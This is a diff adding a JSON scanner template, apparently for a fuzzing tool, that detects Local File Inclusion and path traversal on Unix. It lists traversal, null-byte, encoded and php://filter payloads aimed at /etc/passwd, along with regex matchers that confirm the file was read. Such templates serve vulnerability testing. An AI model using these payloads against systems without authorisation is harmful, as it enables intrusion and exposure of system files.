@@ -1,0 +1,24 @@
+{
+  "id": "lfi-unix",
+  "type": "fuzz",
+  "attack": "params",
+  "vuln_type": "lfi",
+  "info": {
+    "name": "Local File Inclusion / Path Traversal (Unix)",
+    "severity": "high",
+    "type": "lfi",
+    "description": "Parametro inclui /etc/passwd via traversal - LFI confirmado.",
+    "tags": ["lfi", "traversal", "injection", "fuzz"]
+  },
+  "payloads": [
+    "/etc/passwd", "../../../../../../etc/passwd", "../../../../../../etc/passwd%00",
+    "....//....//....//....//etc/passwd", "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+    "php://filter/convert.base64-encode/resource=/etc/passwd"
+  ],
+  "matchers_condition": "or",
+  "matchers": [
+    {"type": "regex", "part": "body", "regex": ["root:.*:0:0:", "daemon:.*:/usr/sbin"]},
+    {"type": "regex", "part": "body", "regex": ["cm9vdDp4OjA6MDo"]}
+  ],
+  "extractors": [{"type": "regex", "part": "body", "regex": ["root:.*:0:0:[^\\n]*"]}]
+}
